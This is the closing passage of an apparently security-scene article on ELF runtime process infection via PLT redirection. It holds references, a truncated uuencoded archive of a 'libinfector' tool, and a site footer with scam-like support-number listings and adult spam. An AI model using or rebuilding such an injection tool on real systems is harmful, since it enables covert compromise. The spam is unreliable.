+got : address of the .got.plt section in the process;
+rel_plt : address of the .rel.plt section in the process;
+rel_plt_size : number of entries in the .rel.plt section;
+
+6. References
+
+Shared Library Call Redirection Using ELF PLT Infection - Silvio Cesare - http://www.phiral.net/lib-redirection.txt
+Runtime Process Infection - Anonymous - http://www.phrack.org/phrack/59/p59-0x08.txt
+
+Runtime Process Infection 2 - Ares - http://ares.x25zine.org/ES/txt/0x4553-\Runtime_Process_Infecting.htm
+
+Intel386 Architecture Processor Supplement Fourth Edition - http://www.caldera.com/developers/devspecs/abi386-4.pdf
+
+Elf specification - http://x86.ddj.com/ftp/manuals/tools/elf.pdf
+
+
+begin 644 libinfector-1.0.tar.gz 
+M'XL(`,(9_D,``^Q;?VP;UWU_E"B11\JV9,EVFCCI6?(/2J8E4J)D1_X1R])9 
+MT2*)FDA5SF+C<B*/$FV*Q_".LN/4;0*G6Q4U6YMD:X9YP)`$ZX"U:98%79<% 
+
+... 
+
+MX"28`!=5"-VHEH#UP'4#U==",SQ0`SSS`W6`,S\TK\,#!&]^Q]6YQ9+G-16J 
+M%1#E"(ZR`YXV0%-("K5D](PIM]D0;//H^H=1,`I&P2@8!:-@%(R"43"L``"6 
+'\MK"`/`````` 
+` 
+end
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+Famicom: Takahashi Meijin no Bōken Tō 2
+famicom carts
+@Nintendo • 5 years ago
+GD-ROM "Swap Trick" Ripping Process - The Main Guide
+Dreamcast
+@Dreamcast • 8 years ago
+{{Complete}}™ {[List]} of QuickBooKs® Payroll Support © SUPPORT℗ Contact Numbers — 24/7 Live Person Assistance GUide
+QuickBookspayrollsupport
+@red221 • 11 months ago
+{{Complete}}™ {[List]} of QuickBooKs® Desktop Support © SUPPORT℗ Contact Numbers — 24/7 Live Person Assistance GUide
+QuickBooksdesktopSupport
+@red221 • 11 months ago
+The Complete Guide to Setting Up Evox.ini
+xbox
+@xbox • 8 years ago
+Complete Guide to Home Canning
+Survival guides
+@lilly • 2 years ago
+Understanding the Xbox boot process/Flash structures
+xbox
+@xbox • 2 years ago
+The Egyptian embalming process
+Egypt
+@Pharaoh • 3 years ago
+Process and Experience of Enlightenment
+BuddhaNetBBS
+@eZine • 3 years ago
+Messianic symbolism in the exploration process of Christopher Columbus
+lostworlds
+@lostcivilizations • 3 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 12 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 12 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 13 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 18 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
